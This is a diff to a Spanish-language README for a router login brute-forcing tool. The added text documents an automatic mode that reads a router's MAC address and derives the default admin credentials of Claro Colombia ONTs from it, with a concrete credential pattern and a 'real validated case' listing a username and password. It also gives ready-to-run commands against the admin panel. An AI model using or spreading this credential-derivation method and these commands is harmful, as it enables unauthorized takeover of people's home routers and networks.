@@ -38,10 +38,29 @@ python3 routerbrute.py -u https://192.168.1.1/ --isp auto --mac 22B6D2 \
 # 4) caso real ya validado: ONT Skyworth de Claro Colombia
 #    https://192.168.40.1/ → usuario Wifi@22B6D2 / clave W1f1s3t.B6D2
 python3 routerbrute.py -u https://192.168.40.1/ --ssid <SSID-Claro-22B6D2> --isp claro
+
+# 5) flujo automático: identifica la MAC del router, normaliza los últimos
+#    6 hex, detecta operador/fabricante y prueba primero las credenciales
+#    derivadas (Claro: Wifi@<MAC6> / W1f1s3t.<MAC4>)
+python3 routerbrute.py -u https://192.168.40.1/cgi-bin/index2.asp --auto \
+    --threads 2 --delay 0.3 --stop-on-lockout
+
+# 6) probar SOLO las derivadas de la MAC (sin recorrer el diccionario grande)
+python3 routerbrute.py -u https://192.168.40.1/cgi-bin/index2.asp --derive \
+    --threads 2 --delay 0.3 --stop-on-lockout
 ```
 
 ## Notas clave
 
+- **Flujo automático** (`--auto`): obtiene la MAC del router (panel, SSID o
+  tabla de vecinos/ARP), la normaliza a sus últimos 6 hex, identifica
+  operador/fabricante y prueba primero las credenciales derivadas
+  (`Wifi@<MAC6>` / `W1f1s3t.<MAC4>` en Claro), con variantes ±1..±3 del último
+  dígito por si la MAC L2 no coincide con la usada por el operador.
+- **Solo derivadas** (`--derive`, alias `--only-derived`): mismo flujo de MAC
+  y operador, pero prueba **únicamente** las plantillas derivadas de la
+  MAC/SSID (p.ej. ~82 combinaciones en Claro) y termina, sin listas fijas,
+  genéricas ni CSV.
 - **Perfiles por ISP** (`ISP_PROFILES`): plantillas derivadas de la MAC/SSID y
   huellas para detectar el operador. Claro Colombia (Skyworth/SDMC/Huawei):
   usuario `Wifi@{MAC6}`, contraseña `W1f1s3t.{MAC4}`. Tigo/UNE, Movistar, ETB,
